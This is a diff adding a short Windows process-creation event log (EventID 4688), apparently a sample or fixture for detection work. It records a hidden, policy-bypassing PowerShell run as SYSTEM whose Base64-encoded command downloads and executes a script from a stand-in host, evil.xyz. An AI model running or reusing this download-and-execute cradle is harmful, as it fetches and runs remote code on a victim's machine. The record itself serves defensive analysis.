@@ -1,0 +1,6 @@
+EventID: 4688
+Process Name: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+Process Command Line: powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand aW52b2tlLWV4cHJlc3Npb24gKG5ldy1vYmplY3QgbmV0LndlYmNsaWVudCkuZG93bmxvYWRzdHJpbmcoJ2h0dHA6Ly9ldmlsLnh5ei9wYXlsb2FkLnBzMScp
+Parent Process: C:\Windows\System32\cmd.exe
+User: NT AUTHORITY\SYSTEM
+Summary: Suspicious PowerShell process initiated in hidden mode bypassing execution policies and executing a Base64 encoded string payload to download a remote script.
